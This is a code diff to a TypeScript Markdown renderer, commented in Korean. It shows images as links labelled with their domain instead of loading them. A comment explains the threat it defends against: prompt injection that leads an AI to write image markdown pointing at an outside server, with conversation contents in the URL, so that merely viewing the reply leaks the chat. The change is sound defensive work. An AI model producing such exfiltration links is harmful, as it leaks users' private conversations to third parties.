@@ -10,6 +10,16 @@ interface MarkdownProps {
 
 const linkProps = { target: '_blank', rel: 'noopener noreferrer' } as const
 
+// 주소에서 도메인만 꺼냄 (예: https://example.com/a.png → example.com)
+// 도메인이 없는 주소(상대 경로 등)는 주소를 그대로 보여 줌
+const getHost = (url: string) => {
+  try {
+    return new URL(url).host || url
+  } catch {
+    return url
+  }
+}
+
 const components: Components = {
   // 링크는 새 탭으로 열어 공부하던 화면을 벗어나지 않게 함
   // (noopener: 열린 페이지가 이 화면을 조작하지 못하게 막음)
@@ -21,10 +31,11 @@ const components: Components = {
   // 이미지는 불러오지 않고 링크로만 보여 줌 (눌러야 열림)
   // 이미지는 화면에 그리는 순간 브라우저가 그 주소로 요청을 보냄
   // AI가 프롬프트 인젝션으로 ![](https://외부서버/?data=대화내용) 같은 이미지를 쓰게 되면, 보기만 해도 대화 내용이 외부로 새어 나감
+  // 설명 글자만 보이면 어디로 가는지 모르므로 도메인을 함께 보여 줌 (예: 이미지: 설명 (example.com))
   img: ({ src, alt }) =>
     typeof src === 'string' && src ? (
       <a href={src} {...linkProps}>
-        이미지: {alt || src}
+        이미지: {alt ? `${alt} (${getHost(src)})` : getHost(src)}
       </a>
     ) : (
       <span>{alt}</span>
